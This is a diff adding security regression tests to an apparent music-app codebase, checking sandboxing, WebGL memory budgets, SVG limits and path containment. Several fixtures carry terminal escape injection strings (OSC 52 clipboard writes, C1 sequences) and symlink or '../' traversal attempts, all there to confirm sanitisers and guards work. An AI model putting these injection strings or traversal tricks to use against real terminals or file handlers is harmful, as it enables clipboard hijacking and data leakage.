+    const envCheckIdx = electronMainSrc.indexOf("findFatalPackagedEnvVars(process.env)");
+    const cliBlockIdx = electronMainSrc.indexOf("isBlockedPackagedCliLaunch(");
+    assert.ok(envCheckIdx > 0 && cliBlockIdx > 0, "expected both packaged startup guards in electron/main.ts");
+    assert.ok(
+      envCheckIdx < cliBlockIdx,
+      "findFatalPackagedEnvVars() must run BEFORE isBlockedPackagedCliLaunch() so --omnisynth-cli cannot bypass SIGKILL",
+    );
+    assert.match(
+      electronMainSrc,
+      /fatalEnvVars\.includes\("NODE_V8_COVERAGE"\)\s*\|\|\s*fatalEnvVars\.includes\("NODE_COMPILE_CACHE"\)/,
+      "SIGKILL exit guard must cover both NODE_V8_COVERAGE and NODE_COMPILE_CACHE",
+    );
+
+    const renderPageSrc = readFileSync(join(process.cwd(), "cli", "render-page", "main.ts"), "utf8");
+    assert.match(renderPageSrc, /allowUntrustedContext:\s*\(\)\s*=>\s*.*inQueryArcDepth === 0/);
+    assert.match(renderPageSrc, /allowUntrustedRegistration:\s*\(\)\s*=>\s*.*inQueryArcDepth === 0/);
+    assert.match(renderPageSrc, /Render host setTimeout\(\) is disabled/);
+    assert.match(renderPageSrc, /Render host setInterval\(\) is disabled/);
+  }
+
+  // 10. Terminal escape injection sanitized across mixchain, render song.bpm, compose C1, and cli/main.ts.
+  {
+    const { directiveMix } = await import("../mixchain.ts");
+    assert.throws(
+      () => directiveMix('// @mix {"\\u001b]52;c;dGVzdA==\\u0007": 1}\n'),
+      (err: unknown) => {
+        const msg = err instanceof Error ? err.message : String(err);
+        return !msg.includes("\x1b") && !msg.includes("\x07") && msg.includes("unknown key");
+      },
+      "directiveMix unknown-key errors must strip terminal escape sequences",
+    );
+
+    const { songLength, validateSong } = await import("../render.ts");
+    const badSong = { bpm: "\x1b]52;c;dGVzdA==\x07", tracks: [] } as unknown as Parameters<typeof validateSong>[0];
+    const check = validateSong(badSong, []);
+    assert.equal(check.errors.some((e) => e.includes("\x1b") || e.includes("\x07")), false, "validateSong must sanitize song.bpm");
+    assert.throws(
+      () => songLength(badSong),
+      (err: unknown) => {
+        const msg = err instanceof Error ? err.message : String(err);
+        return !msg.includes("\x1b") && !msg.includes("\x07");
+      },
+      "songLength must sanitize song.bpm",
+    );
+
+    const { sanitizeComposeHeaderField } = await import("../compose.ts");
+    const c1Cleaned = sanitizeComposeHeaderField("Track \x9b31mINJECTED\x9b0m", 80);
+    assert.equal(/[\x00-\x1f\x7f-\x9f]/.test(c1Cleaned), false, "sanitizeComposeHeaderField must strip C1 control chars");
+  }
+
+  // 11. bevy-slice/scripts/notices.py safe_notice_file containment check.
+  {
+    const noticesScript = join(process.cwd(), "bevy-slice", "scripts", "notices.py");
+    const tmpDir = mkdtempSync(join(tmpdir(), "omnisynth-notices-test-"));
+    try {
+      const crateDir = join(tmpDir, "crate");
+      const outsideFile = join(tmpDir, "secret.txt");
+      mkdirSync(crateDir, { recursive: true });
+      writeFileSync(outsideFile, "TOP SECRET");
+      writeFileSync(join(crateDir, "LICENSE"), "MIT OK");
+      writeFileSync(join(crateDir, "LICENSE.pem"), "PRIVATE KEY");
+      symlinkSync(outsideFile, join(crateDir, "NOTICE-escape"));
+      const pyCheck = spawnSync(
+        "python3",
+        [
+          "-c",
+          `
+import ast, pathlib
+src = pathlib.Path(${JSON.stringify(noticesScript)}).read_text()
+tree = ast.parse(src)
+ns = {"Path": pathlib.Path}
+for node in tree.body:
+    if isinstance(node, (ast.Assign, ast.FunctionDef)):
+        if isinstance(node, ast.Assign) and any(isinstance(t, ast.Name) and t.id in ("SENSITIVE_EXTS", "SENSITIVE_NAMES") for t in node.targets):
+            exec(compile(ast.Module(body=[node], type_ignores=[]), "<notices>", "exec"), ns)
+        elif isinstance(node, ast.FunctionDef) and node.name == "safe_notice_file":
+            exec(compile(ast.Module(body=[node], type_ignores=[]), "<notices>", "exec"), ns)
+fn = ns["safe_notice_file"]
+root = pathlib.Path(${JSON.stringify(crateDir)}).resolve(strict=True)
+assert fn(root / "LICENSE", root) == (root / "LICENSE")
+assert fn(root / "../secret.txt", root) is None
+assert fn(pathlib.Path(${JSON.stringify(outsideFile)}), root) is None
+assert fn(root / "NOTICE-escape", root) is None
+assert fn(root / "LICENSE.pem", root) is None
+print("OK")
+`,
+        ],
+        { encoding: "utf8", timeout: 5000 },
+      );
+      assert.equal(pyCheck.status, 0, `notices.py containment check failed: ${pyCheck.stderr}`);
+      assert.equal(pyCheck.stdout.trim(), "OK");
+    } finally {
+      rmSync(tmpDir, { recursive: true, force: true });
+    }
+  }
+});
+
+test("Pass 58: WebGL double-delete & generateMipmap base-level, ImageBitmap/CSSStyleSheet seals, SVG pattern/mask/webkit-logical bounds, clearInlineHandlers getter isolation, Promise APIs, NamedNodeMap, WindowProperties, CLI render-page eval gate & CLI escape sanitization", async () => {
+  const { pathToFileURL } = await import("node:url");
+  const { readFileSync } = await import("node:fs");
+  const { join, resolve } = await import("node:path");
+  const { spawnSync } = await import("node:child_process");
+
+  const graphicsUrl = pathToFileURL(resolve(process.cwd(), "shared/graphics-budget.ts")).href;
+  const frameUrl = pathToFileURL(resolve(process.cwd(), "shared/frame-sandbox.ts")).href;
+  const strudelSandboxUrl = pathToFileURL(resolve(process.cwd(), "shared/strudel-sandbox.ts")).href;
+
+  // 1 & 2 & 3. WebGL double-delete VRAM retention, WebGL2 generateMipmap TEXTURE_BASE_LEVEL,
+  // and ImageBitmap.prototype / CSSStyleSheet.prototype sealing against .then hijacking.
+  {
+    const childScript = `
+      import assert from "node:assert/strict";
+      const fboBindings = new WeakMap();
+      const vaoEboBindings = new WeakMap();
+      const tfBindings = new WeakMap();
+      class FakeGL2 {
+        constructor() {
+          this._boundTex = null;
+          this._boundRb = null;
+          this._boundBuf = null;
+          this._boundFbo = null;
+          this._boundVao = null;
+          this._boundTf = null;
+          this._baseLevel = 0;
+          this._tfActive = false;
+          this._deleted = new WeakSet();
+        }
+        createTexture() { return { kind: "tex" }; }
+        createRenderbuffer() { return { kind: "rb" }; }
+        createBuffer() { return { kind: "buf" }; }
+        createFramebuffer() { return { kind: "fbo" }; }
+        createVertexArray() { return { kind: "vao" }; }
+        createTransformFeedback() { return { kind: "tf" }; }
+        bindTexture(_t, o) { this._boundTex = o; }
+        bindRenderbuffer(_t, o) { this._boundRb = o; }
+        bindBuffer(t, o) {
+          this._boundBuf = o;
+          if (t === 0x8893 && this._boundVao) vaoEboBindings.set(this._boundVao, o);
+        }
+        bindFramebuffer(_t, o) { this._boundFbo = o; }
+        bindVertexArray(o) { this._boundVao = o; }
+        bindTransformFeedback(_t, o) { this._boundTf = o; }
+        bindBufferBase(t, idx, o) {
+          if (t === 0x8c8e && this._boundTf) {
+            let m = tfBindings.get(this._boundTf);
+            if (!m) { m = new Map(); tfBindings.set(this._boundTf, m); }
+            m.set(idx, o);
+          }
+        }
+        texParameteri(_t, pname, v) { if (pname === 0x813c) this._baseLevel = v; }
+        getTexParameter(_t, pname) { return pname === 0x813c ? this._baseLevel : 0; }
+        texImage2D() {}
+        renderbufferStorage() {}
+        bufferData() {}
+        generateMipmap() {}
+        framebufferTexture2D(_t, att, _tt, tex) {
+          if (this._boundFbo) {
+            let m = fboBindings.get(this._boundFbo);
+            if (!m) { m = new Map(); fboBindings.set(this._boundFbo, m); }
+            m.set(att, tex);
+          }
+        }
+        framebufferRenderbuffer(_t, att, _rbt, rb) {
+          if (this._boundFbo) {
+            let m = fboBindings.get(this._boundFbo);
+            if (!m) { m = new Map(); fboBindings.set(this._boundFbo, m); }
+            m.set(att, rb);
+          }
+        }
+        getFramebufferAttachmentParameter(_t, att, pname) {
+          const obj = this._boundFbo ? fboBindings.get(this._boundFbo)?.get(att) ?? null : null;
+          if (pname === 0x8cd0) return obj ? (obj.kind === "tex" ? 0x1702 : 0x8d41) : 0;
+          if (pname === 0x8cd1) return obj;
+          return null;
+        }
+        getParameter(p) {
+          if (p === 0x8069) return this._boundTex;
+          if (p === 0x8ca7) return this._boundRb;
+          if (p === 0x8894 || p === 0x8895) return this._boundBuf;
+          if (p === 0x8ca6 || p === 0x8caa) return this._boundFbo;
+          if (p === 0x85b5) return this._boundVao;
+          if (p === 0x8e25) return this._boundTf;
+          if (p === 0x8e24) return this._tfActive;
+          if (p === 0x8c8b) return 4; // MAX_TRANSFORM_FEEDBACK_SEPARATE_ATTRIBS
+          return null;
+        }
+        getIndexedParameter(t, idx) {
+          if (t === 0x8c8f && this._boundTf) return tfBindings.get(this._boundTf)?.get(idx) ?? null;
+          return null;
+        }
+        deleteTexture(o) {
+          if (this._deleted.has(o)) return; // GL spec: 2nd delete is a no-op!
+          this._deleted.add(o);
+        }
+        deleteRenderbuffer(o) {
+          if (this._deleted.has(o)) return;
+          this._deleted.add(o);
+        }
+        deleteBuffer(o) {
+          if (this._deleted.has(o)) return;
+          this._deleted.add(o);
+        }
+        deleteFramebuffer() {}
+        deleteVertexArray() {}
+        deleteTransformFeedback() {}
+        isTransformFeedback() { return false; }
+      }
+      class FakeImageBitmap {
+        constructor(w, h) { this._w = w; this._h = h; this.closed = false; }
+        get width() { return this._w; }
+        get height() { return this._h; }
+        close() { this.closed = true; }
+      }
+      class FakeCSSStyleSheet {
+        replace() { return Promise.resolve(this); }
+        replaceSync() {}
+        insertRule() { return 0; }
+        addRule() {}
+      }
+      globalThis.WebGL2RenderingContext = FakeGL2;
+      globalThis.ImageBitmap = FakeImageBitmap;
+      globalThis.CSSStyleSheet = FakeCSSStyleSheet;
+      globalThis.createImageBitmap = () => Promise.resolve(new FakeImageBitmap(1024, 1024));
+
+      const { installGraphicsAllocationGuards } = await import(${JSON.stringify(graphicsUrl)});
+      let epoch = 1;
+      const budgets = installGraphicsAllocationGuards({
+        maxDim: 4096,
+        maxLiveWebglBytes: 128 * 1024 * 1024,
+        maxLiveGraphicsBytes: 64 * 1024 * 1024,
+        asyncEpoch: { getEpoch: () => epoch },
+      });
+
+      // A. Double-delete texture/renderbuffer/buffer while container is bound MUST NOT drop VRAM budget.
+      const gl = new FakeGL2();
+      const fbo = gl.createFramebuffer();
+      const tex = gl.createTexture();
+      gl.bindTexture(0x0de1, tex);
+      gl.texImage2D(0x0de1, 0, 0x8814 /* RGBA32F */, 1024, 1024, 0, 0x1908, 0x1406, null); // 16 MiB
+      gl.bindFramebuffer(0x8d40, fbo);
+      gl.framebufferTexture2D(0x8d40, 0x8ce0, 0x0de1, tex, 0);
+      gl.bindFramebuffer(0x8d40, null);
+      gl.deleteTexture(tex); // 1st delete while fbo unbound -> VRAM stays pinned
+      assert.equal(budgets.webgl.liveBytes(), 16 * 1024 * 1024);
+      gl.bindFramebuffer(0x8d40, fbo);
+      gl.deleteTexture(tex); // 2nd delete while fbo bound -> must NOT release VRAM!
+      assert.equal(budgets.webgl.liveBytes(), 16 * 1024 * 1024, "second deleteTexture must not bypass FBO retainer");
+      gl.deleteFramebuffer(fbo);
+      assert.equal(budgets.webgl.liveBytes(), 0, "deleting FBO must release retained texture VRAM");
+
+      // Double-delete buffer after active transform feedback -> must NOT drop VRAM budget.
+      const tf = gl.createTransformFeedback();
+      const buf = gl.createBuffer();
+      gl.bindTransformFeedback(0x8e22, tf);
+      gl.bindBuffer(0x8892, buf);
+      gl.bufferData(0x8892, 8 * 1024 * 1024, 0x88e4);
+      gl.bindBufferBase(0x8c8e, 0, buf);
+      gl._tfActive = true;
+      gl.deleteBuffer(buf); // 1st delete during active TF -> remains retained
+      assert.equal(budgets.webgl.liveBytes(), 8 * 1024 * 1024);
+      gl._tfActive = false;
+      gl.deleteBuffer(buf); // 2nd delete after endTransformFeedback -> GL no-op, must stay retained!
+      assert.equal(budgets.webgl.liveBytes(), 8 * 1024 * 1024, "second deleteBuffer must not bypass TF retainer");
+      gl.deleteTransformFeedback(tf);
+      assert.equal(budgets.webgl.liveBytes(), 0);
+
+      // B. WebGL2 generateMipmap with TEXTURE_BASE_LEVEL > 0 must bill mipchain from base level and cap single texture.
+      const mipTex = gl.createTexture();
+      gl.bindTexture(0x0de1, mipTex);
+      gl.texParameteri(0x0de1, 0x813c /* TEXTURE_BASE_LEVEL */, 1);
+      gl.texImage2D(0x0de1, 1, 0x8814 /* RGBA32F */, 1024, 1024, 0, 0x1908, 0x1406, null); // 16 MiB at level 1
+      assert.equal(budgets.webgl.liveBytes(), 16 * 1024 * 1024);
+      gl.generateMipmap(0x0de1);
+      assert.equal(
+        budgets.webgl.liveBytes(),
+        16 * 1024 * 1024 + Math.ceil((16 * 1024 * 1024) / 3),
+        "generateMipmap must charge mipchain bytes from TEXTURE_BASE_LEVEL=1",
+      );
+      gl.deleteTexture(mipTex);
+
+      const maxTex = gl.createTexture();
+      gl.bindTexture(0x0de1, maxTex);
+      gl.texParameteri(0x0de1, 0x813c, 1);
+      gl.texImage2D(0x0de1, 1, 0x8814 /* RGBA32F */, 2048, 2048, 0, 0x1908, 0x1406, null); // 64 MiB at level 1
+      assert.throws(() => gl.generateMipmap(0x0de1), /per-texture limit/i, "64 MiB + mipchain must exceed single-texture cap");
+      gl.deleteTexture(maxTex);
+
+      // C. ImageBitmap.prototype & CSSStyleSheet.prototype must be sealed non-extensible against .then hijacking.
+      assert.equal(Object.isExtensible(ImageBitmap.prototype), false, "ImageBitmap.prototype must be non-extensible");
+      assert.equal(Object.isExtensible(CSSStyleSheet.prototype), false, "CSSStyleSheet.prototype must be non-extensible");
+      assert.throws(() => { Object.defineProperty(ImageBitmap.prototype, "then", { value() {} }); }, TypeError);
+      assert.throws(() => { Object.defineProperty(CSSStyleSheet.prototype, "then", { value() {} }); }, TypeError);
+      console.log("PASS58_WEBGL_SEAL_OK");
+    `;
+    const run = spawnSync(process.execPath, ["--input-type=module", "-e", childScript], { encoding: "utf8", timeout: 15000 });
+    assert.equal(run.status, 0, `Pass 58 WebGL/seal child test failed:\n${run.stderr}`);
+    assert.match(run.stdout, /PASS58_WEBGL_SEAL_OK/);
+  }
+
+  // 4 & 5. SVG patternContentUnits, maskContentUnits, mask region bounds, mask oversized geometry, and -webkit-logical-* CSS aliases.
+  {
+    const { inspectSvgPayload } = await import("../../shared/graphics-budget.ts");
+    const enc = (s: string) => new TextEncoder().encode(s);
+
+    assert.equal(
+      inspectSvgPayload(
+        enc('<svg xmlns="http://www.w3.org/2000/svg" width="256" height="256"><defs><pattern id="p" width="1" height="1" patternContentUnits="objectBoundingBox"><rect width="1" height="1"/></pattern></defs><rect width="256" height="256" fill="url(#p)"/></svg>'),
+      ).ok,
+      false,
+      "patternContentUnits=objectBoundingBox must be rejected",
+    );
+    assert.equal(
+      inspectSvgPayload(
+        enc('<svg xmlns="http://www.w3.org/2000/svg" width="256" height="256"><defs><pattern id="p" width="1" height="1" patternContentUnits="userSpaceOnUse"><rect width="16" height="16"/></pattern></defs><rect width="256" height="256" fill="url(#p)"/></svg>'),
+      ).ok,
+      true,
+      "patternContentUnits=userSpaceOnUse must remain allowed",
+    );
+    assert.equal(
+      inspectSvgPayload(
+        enc('<svg xmlns="http://www.w3.org/2000/svg" width="256" height="256"><defs><mask id="m" maskContentUnits="objectBoundingBox"><rect width="1" height="1" fill="white"/></mask></defs><rect width="256" height="256" mask="url(#m)"/></svg>'),
+      ).ok,
+      false,
+      "maskContentUnits=objectBoundingBox must be rejected",
+    );
+    assert.equal(
+      inspectSvgPayload(
+        enc('<svg xmlns="http://www.w3.org/2000/svg" width="256" height="256"><defs><mask id="m" width="100000" height="100000"><rect width="256" height="256" fill="white"/></mask></defs><rect width="256" height="256" mask="url(#m)"/></svg>'),
+      ).ok,
+      false,
+      "unbounded <mask> objectBoundingBox region must be rejected",
+    );
+    assert.equal(
+      inspectSvgPayload(
+        enc('<svg xmlns="http://www.w3.org/2000/svg" width="256" height="256"><defs><mask id="m" width="1" height="1"><rect width="256" height="256" fill="white"/></mask></defs><rect width="100000" height="100000" mask="url(#m)"/></svg>'),
+      ).ok,
+      false,
+      "oversized element geometry combined with <mask> must be rejected",
+    );
+    assert.equal(
+      inspectSvgPayload(
+        enc('<svg xmlns="http://www.w3.org/2000/svg" width="256" height="256"><defs><mask id="m" maskUnits="objectBoundingBox" maskContentUnits="userSpaceOnUse" width="1.2" height="1.2"><rect width="256" height="256" fill="white"/></mask></defs><rect width="256" height="256" mask="url(#m)"/></svg>'),
+      ).ok,
+      true,
+      "bounded <mask> with userSpaceOnUse content must remain allowed",
+    );
+    for (const prop of [
+      "-webkit-logical-width",
+      "-webkit-logical-height",
+      "-webkit-min-logical-width",
+      "-webkit-min-logical-height",
+      "-webkit-max-logical-width",
+      "-webkit-max-logical-height",
+    ]) {
+      assert.equal(
+        inspectSvgPayload(
+          enc(`<svg xmlns="http://www.w3.org/2000/svg" width="100" height="100"><rect style="${prop}:16384px"/></svg>`),
+        ).ok,
+        false,
+        `SVG inline style ${prop} must be rejected`,
+      );
+      assert.equal(
+        inspectSvgPayload(
+          enc(`<svg xmlns="http://www.w3.org/2000/svg" width="100" height="100"><style>rect{${prop}:16384px;}</style><rect/></svg>`),
+        ).ok,
+        false,
+        `SVG <style> ${prop} must be rejected`,
+      );
+    }
+  }
+
+  // 6 & 7 & 8 & 9. clearInlineHandlers getter isolation, unblocked Promise API lockdown,
+  // WindowProperties Reflect.set / Object.assign / __defineGetter__ / scrubBlockedProtos, and DOM seals.
+  {
+    const childScript = `
+      import assert from "node:assert/strict";
+      import {
+        installUntrustedFrameSandbox,
+        installScopedEventListeners,
+        installGlobalDefineGuard,
+        DEFAULT_BLOCKED_GLOBALS,
+        BLOCKED_NAVIGATOR_GETTERS,
+      } from ${JSON.stringify(frameUrl)};
+      import { lockSandboxBuiltins } from ${JSON.stringify(strudelSandboxUrl)};
+
+      // Verify newly blocked Promise/IPC APIs are in export lists.
+      assert.ok(DEFAULT_BLOCKED_GLOBALS.includes("fetchLater"));
+      for (const p of ["getInstalledRelatedApps", "setAppBadge", "clearAppBadge", "ink", "virtualKeyboard", "devicePosture"]) {
+        assert.ok(BLOCKED_NAVIGATOR_GETTERS.includes(p), "missing blocked navigator prop: " + p);
+      }
+
+      // Install sandbox on synthetic Document/Element/ScreenOrientation and verify methods throw.
+      class FakeDocument {
+        get cookie() { return ""; }
+        set cookie(_) {}
+        hasStorageAccess() { return Promise.resolve(true); }
+        requestStorageAccess() { return Promise.resolve(); }
+        requestStorageAccessFor() { return Promise.resolve(); }
+        exitFullscreen() { return Promise.resolve(); }
+        webkitExitFullscreen() { return Promise.resolve(); }
+        exitPointerLock() {}
+      }
+      class FakeElement {
+        requestFullscreen() { return Promise.resolve(); }
+        webkitRequestFullscreen() { return Promise.resolve(); }
+        requestPointerLock() { return Promise.resolve(); }
+      }
+      class FakeScreenOrientation {
+        lock() { return Promise.resolve(); }
+      }
+      // Let Node 22's lazy undici llhttp WebAssembly initialization settle before
+      // installUntrustedFrameSandbox() deletes globalThis.WebAssembly.
+      if (typeof fetch === "function") {
+        try { await fetch("http://127.0.0.1:1", { signal: AbortSignal.timeout(50) }); } catch {}
+      }
+      await new Promise((r) => setTimeout(r, 50));
+      globalThis.Document = FakeDocument;
+      globalThis.Element = FakeElement;
+      globalThis.ScreenOrientation = FakeScreenOrientation;
+      globalThis.fetchLater = () => {};
+      installUntrustedFrameSandbox({ label: "Pass58Frame" });
+      assert.equal(globalThis.fetchLater, undefined);
+      const fd = new FakeDocument();
+      const fe = new FakeElement();
+      const fso = new FakeScreenOrientation();
+      for (const m of ["hasStorageAccess", "requestStorageAccess", "requestStorageAccessFor", "exitFullscreen", "webkitExitFullscreen", "exitPointerLock"]) {
+        assert.throws(() => fd[m](), /disabled in Pass58Frame/);
+      }
+      for (const m of ["requestFullscreen", "webkitRequestFullscreen", "requestPointerLock"]) {
+        assert.throws(() => fe[m](), /disabled in Pass58Frame/);
+      }
+      assert.throws(() => fso.lock(), /disabled in Pass58Frame/);
+
+      // clearInlineHandlers must NEVER invoke untrusted getters installed on Document.prototype or document itself.
+      class FakeET { addEventListener() {} removeEventListener() {} }
+      class FakePerf extends FakeET {
+        get onresourcetimingbufferfull() { return this._ortbf ?? null; }
+        set onresourcetimingbufferfull(v) { this._ortbf = v; }
+      }
+      class FakeDocET extends FakeET {
+        constructor() { super(); this._onclick = null; }
+        get onclick() { return this._onclick; }
+        set onclick(v) { this._onclick = v; }
+      }
+      const docInst = new FakeDocET();
+      const fakeWin = {
+        EventTarget: FakeET,
+        Performance: FakePerf,
+        Document: FakeDocET,
+        document: docInst,
+        onclick: null,
+      };
+      const scoped = installScopedEventListeners({ target: fakeWin, label: "Pass58Inline" });
+      docInst.onclick = () => {};
+      assert.equal(typeof docInst._onclick, "function");
+      let protoGetterFired = 0;
+      let ownGetterFired = 0;
+      Object.defineProperty(FakeDocET.prototype, "onresourcetimingbufferfull", {
+        configurable: false,
+        get() { protoGetterFired++; return null; },
+      });
+      Object.defineProperty(docInst, "onclick", {
+        configurable: false,
+        get() { ownGetterFired++; return null; },
+      });
+      scoped.resetEpoch();
+      assert.equal(protoGetterFired, 0, "clearInlineHandlers must not invoke untrusted prototype on* getter");
+      assert.equal(ownGetterFired, 0, "clearInlineHandlers must not invoke untrusted own shadowing on* getter");
+      assert.equal(docInst._onclick, null, "captured native onclick setter must still clear underlying handler");
+
+      // installGlobalDefineGuard must block Reflect.set, Object.assign, __defineGetter__, __defineSetter__
+      // on global prototypes (WindowProperties) and scrubBlockedProtos() must delete Symbol keys added via [[Set]].
+      const fakeWindowProps = {};
+      const fakeWindowProto = Object.create(fakeWindowProps);
+      const fakeGlobal = Object.create(fakeWindowProto);
+      const fakeObjProto = Object.create(Object.prototype);
+      fakeObjProto.__defineGetter__ = Object.prototype.__defineGetter__;
+      fakeObjProto.__defineSetter__ = Object.prototype.__defineSetter__;
+      const fakeObject = {
+        prototype: fakeObjProto,
+        defineProperty: Object.defineProperty.bind(Object),
+        defineProperties: Object.defineProperties.bind(Object),
+        assign: Object.assign.bind(Object),
+        seal: Object.seal.bind(Object),
+        freeze: Object.freeze.bind(Object),
+        preventExtensions: Object.preventExtensions.bind(Object),
+        setPrototypeOf: Object.setPrototypeOf.bind(Object),
+      };
+      const fakeReflect = {
+        defineProperty: Reflect.defineProperty.bind(Reflect),
+        preventExtensions: Reflect.preventExtensions.bind(Reflect),
+        set: Reflect.set.bind(Reflect),
+        setPrototypeOf: Reflect.setPrototypeOf.bind(Reflect),
+      };
+      fakeGlobal.Object = fakeObject;
+      fakeGlobal.Reflect = fakeReflect;
+      const guard = installGlobalDefineGuard({ target: fakeGlobal, label: "Pass58Define" });
+      guard.enable();
+
+      const sym = Symbol("wpPersist");
+      assert.equal(fakeReflect.set(fakeWindowProps, sym, 1), false, "Reflect.set on WindowProperties must return false");
+      assert.throws(() => fakeObject.assign(fakeWindowProps, { [sym]: 1 }), /global prototypes/);
+      assert.throws(() => fakeObjProto.__defineGetter__.call(fakeWindowProps, sym, () => 1), /global prototypes/);
+      assert.throws(() => fakeObjProto.__defineSetter__.call(fakeWindowProps, sym, () => {}), /global prototypes/);
+
+      // Direct [[Set]] bypasses Object/Reflect wrappers, so scrubBlockedProtos() must remove it on reset.
+      fakeWindowProps[sym] = { leaked: true };
+      assert.ok(Object.getOwnPropertyDescriptor(fakeWindowProps, sym), "direct [[Set]] added Symbol key");
+      guard.scrubBlockedProtos();
+      assert.equal(Object.getOwnPropertyDescriptor(fakeWindowProps, sym), undefined, "scrubBlockedProtos must remove added WindowProperties Symbol keys");
+
+      // lockSandboxBuiltins must seal NamedNodeMap and core DOM prototypes when present.
+      class FakeNamedNodeMap { item() { return null; } get length() { return 0; } }
+      const sealTarget = {
+        Object: Object,
+        NamedNodeMap: FakeNamedNodeMap,
+        ImageBitmap: class {},
+        CSSStyleSheet: class {},
+      };
+      lockSandboxBuiltins({ target: sealTarget, includeIterators: false });
+      assert.equal(Object.isExtensible(FakeNamedNodeMap.prototype), false, "NamedNodeMap.prototype must be sealed");
+      console.log("PASS58_FRAME_OK");
+    `;
+    const run = spawnSync(process.execPath, ["--input-type=module", "-e", childScript], { encoding: "utf8", timeout: 15000 });
+    assert.equal(run.status, 0, `Pass 58 frame child test failed:\n${run.stderr}`);
+    assert.match(run.stdout, /PASS58_FRAME_OK/);
+
+    // Verify hydra/main.ts captures NamedNodeMap.prototype.{length,item} and all 3 reused frames call scrubBlockedProtos().
+    const hydraSrc = readFileSync(join(process.cwd(), "hydra", "main.ts"), "utf8");
+    assert.match(hydraSrc, /_NamedNodeMapLengthGet/);
+    assert.match(hydraSrc, /_NamedNodeMapItem/);
+    assert.match(hydraSrc, /globalDefineGuard\.scrubBlockedProtos\(\)/);
+
+    const strudelSrc = readFileSync(join(process.cwd(), "strudel", "main.ts"), "utf8");
+    assert.match(strudelSrc, /globalDefineGuard\?\.scrubBlockedProtos\(\)/);
+
+    const renderPageSrc = readFileSync(join(process.cwd(), "cli", "render-page", "main.ts"), "utf8");
+    assert.match(renderPageSrc, /globalDefineGuard\?\.scrubBlockedProtos\(\)/);
+    assert.match(renderPageSrc, /allowUntrustedContext:\s*\(\)\s*=>\s*\(evalExecutionActive \|\| inHostReverbCreate > 0 \|\| activeToneContext !== null\) && inQueryArcDepth === 0/);
+    assert.match(renderPageSrc, /allowUntrustedRegistration:\s*\(\)\s*=>\s*\(evalExecutionActive \|\| inHostReverbCreate > 0 \|\| activeToneContext !== null\) && inQueryArcDepth === 0/);
+
+    const browserSrc = readFileSync(join(process.cwd(), "cli", "browser.ts"), "utf8");
+    assert.match(browserSrc, /hasStorageAccess/);
+    assert.match(browserSrc, /requestFullscreen/);
+    assert.match(browserSrc, /ScreenOrientation\.prototype/);
+  }
+
+  // 10. CLI terminal control-character / ANSI escape sanitization gaps.
+  {
+    const { sanitizeCliBlock } = await import("../../shared/sanitize.ts");
+    const cleaned = sanitizeCliBlock("line1\x1b]52;c;dGVzdA==\x07\r\n\tline2\x9b31mRED\x9b0m");
+    assert.equal(cleaned, "line1]52;c;dGVzdA==\n\tline231mRED0m");
+    assert.equal(/[\x00-\x08\x0b-\x1f\x7f-\x9f]/.test(cleaned), false);
+
+    // readNegative must reject RFC 2822 comments embedding ANSI escape sequences in `at`.
+    const { readNegative } = await import("../samples.ts");
+    const { createHash } = await import("node:crypto");
+    const prevCacheDir = process.env.OMNISYNTH_CACHE_DIR;
+    const tmpCache = mkdtempSync(join(tmpdir(), "omnisynth-pass58-cache-"));
+    try {
+      process.env.OMNISYNTH_CACHE_DIR = tmpCache;
+      const testUrl = "https://example.invalid/pass58-neg-escape-test.wav";
+      const hash = createHash("sha256").update(testUrl).digest("hex").slice(0, 32);
+      const dir = join(tmpCache, "example.invalid");
+      mkdirSync(dir, { recursive: true });
+      const negPath = join(dir, `${hash}.missing.json`);
+      writeFileSync(negPath, JSON.stringify({ status: 404, at: `${new Date().toISOString()} (\x1b[31mINJ\x1b[0m)` }));
+      assert.equal(readNegative(testUrl), null, "readNegative must reject non-ISO-8601 `at` strings with RFC 2822 comments/escapes");
+      writeFileSync(negPath, JSON.stringify({ status: 404, at: new Date().toISOString() }));
+      const valid = readNegative(testUrl);
+      assert.ok(valid && valid.status === 404, "readNegative must accept valid ISO-8601 UTC timestamps");
+    } finally {
+      if (prevCacheDir === undefined) delete process.env.OMNISYNTH_CACHE_DIR;
+      else process.env.OMNISYNTH_CACHE_DIR = prevCacheDir;
+      rmSync(tmpCache, { recursive: true, force: true });
+    }
+
+    // formatMixcheck must strip C0/C1 escape sequences from untrusted filenames and stem names.
+    const { formatMixcheck } = await import("../mixcheck.ts");
+    const fakeReport = {
+      ok: true,
+      scoringVersion: "1",
+      file: "/tmp/evil\x1b[31m\x9b2Jtrack.wav",
+      durationSec: 4,
+      sampleRate: 48000,
+      channels: 2,
+      grid: { kind: "windows" as const, seconds: 2 },
+      target: "headphones" as const,
+      profile: "iphone" as const,
+      scores: { overall: 90 },
+      findings: [{ severity: "warn" as const, source: "stem\x1b[31m", message: "bad\x1b]52;c;x\x07msg", fixes: ["fix\x9b0m"] }],
+      loudness: { integratedLufs: -14, truePeakDb: -1, samplePeakDb: -1, lra: 4, plr: 10, crestDb: 10, shortTermMaxLufs: -12 },
+      bandShares: { sub: 0.2, low: 0.2, lowMid: 0.2, mid: 0.2, highMid: 0.1, high: 0.1 },
+      tilt: { slopeDbPerOct: -4.5, lowDb: 0, mudDb: 0, harshDb: 0, airDb: 0 },
+      stereo: { correlation: 0.9, monoLossDb: 0, bands: [] },
+      lowEnd: { kickPunchDb: 8, sustainedShare: 0.2, kickBassOverlap: 0.1, kickStem: "kick\x1b[31m", bassStem: "bass\x9b0m" },
+      stems: [
+        {
+          name: "lead\x1b]52;c;xx\x07",
+          role: "lead/high" as const,
+          roleFrom: "auto" as const,
+          lufs: -18,
+          centroidHz: 1500,
+          decaySec: 0.2,
+          bandShares: { sub: 0, low: 0, lowMid: 0.1, mid: 0.4, highMid: 0.3, high: 0.2 },
+        },
+      ],
+      masking: [{ where: "bar 1", a: "a\x1b[31m", b: "b\x9b0m", overlap: 0.5, loHz: 200, hiHz: 500, louder: "a\x1b[31m" }],
+      flams: [{ where: "bar 1", source: "snare\x1b[31m", count: 2, medianMs: 12, late: "hat\x9b0m" }],
+      bandTimeline: [],
+    } as unknown as Parameters<typeof formatMixcheck>[0];
+    const formatted = formatMixcheck(fakeReport);
+    assert.equal(/[\x00-\x08\x0b-\x1f\x7f-\x9f]/.test(formatted), false, "formatMixcheck must strip all C0/C1 control sequences");
+
+    const cliMainSrc = readFileSync(join(process.cwd(), "cli", "main.ts"), "utf8");
+    assert.match(cliMainSrc, /process\.stderr\.write\(`omnisynth: \$\{sanitizeCliText\(m\)\}\\n`\)/);
+    assert.match(cliMainSrc, /sanitizeCliBlock\(text\(\)\)/);
